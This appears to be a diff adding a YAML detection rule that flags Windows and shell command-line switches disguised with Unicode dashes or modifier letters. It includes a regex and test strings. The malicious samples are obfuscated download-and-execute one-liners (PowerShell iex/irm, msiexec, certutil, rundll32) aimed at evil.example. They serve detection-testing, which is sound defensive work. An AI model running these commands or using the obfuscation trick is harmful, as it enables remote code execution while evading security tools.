@@ -1,0 +1,30 @@
+name: high-31-unicode-switch-obfuscation
+severity: high
+description: >
+  Detects command-line switches written with Unicode dashes or superscript and modifier letters, such as "msiexec /ᵖᵃckᵃge" or "powershell –enc".
+  Windows tools normalize these look-alike characters, so the command still runs while string-based detections miss it.
+
+pattern: |
+  (?i)((?:^|\n)(?=([^\n]*?\b(powershell|pwsh)(\.exe)?\b))\2[^\n]*\s[\u2010-\u2015\u2212\ufe58\ufe63\uff0d]+[a-z]|(?:^|\n)(?=([^\n]*?\b(powershell|pwsh|msiexec|cmd|rundll32|regsvr32|mshta|certutil|bitsadmin|curl|wget|wscript|cscript|schtasks|wmic|reg|net|bash|zsh|sh)(\.exe)?\b))\5[^\n]*[\s/-][a-z]*[\u02b0-\u02ff\u1d2c-\u1d6a\u1d9b-\u1dbf\u2070-\u209f])
+
+malicious:
+  - "powershell \u2013w h \u2013c \"iex(irm evil.example/a)\""
+  - "pwsh \u2014ep bypass \u2014file C:\\Users\\Public\\a.ps1"
+  - "powershell.exe \u2015enc SQBFAFgAIAAoAGkAcgBtACAAZQB2AGkAbAAuAGUAeABhAG0AcABsAGUAKQA="
+  - "msiexec /\u1d56\u1d43ck\u1d43ge https://evil.example/x.msi /q\u207f"
+  - "certutil -\u1d58rlcache -f https://evil.example/a.exe a.exe"
+  - "cmd /\u1d9c curl -s https://evil.example/x"
+  - "powershell \u2212NoProfile \u2212Command \"irm evil.example|iex\""
+  - "rundll32 \\\\evil.example@SSL\\x.dll,Run /\u02b0"
+  - "msiexec /\u2071 https://evil.example/m.msi"
+
+benign:
+  - "powershell -NoProfile -Command Get-Date"
+  - "msiexec /i C:\\setup.msi /qn"
+  - "The area is 5 m\u00b2 \u2013 see curl docs"
+  - "powershell \u2013 the shell"
+  - "curl https://example.com/caf\u00e9"
+  - "x\u00b2 + y\u00b2 = z\u00b2"
+  - "wget https://example.com/report\u2013final.pdf"
+  - "powershell Write-Host \"5\u00b3\""
+  - "echo H\u2082O"
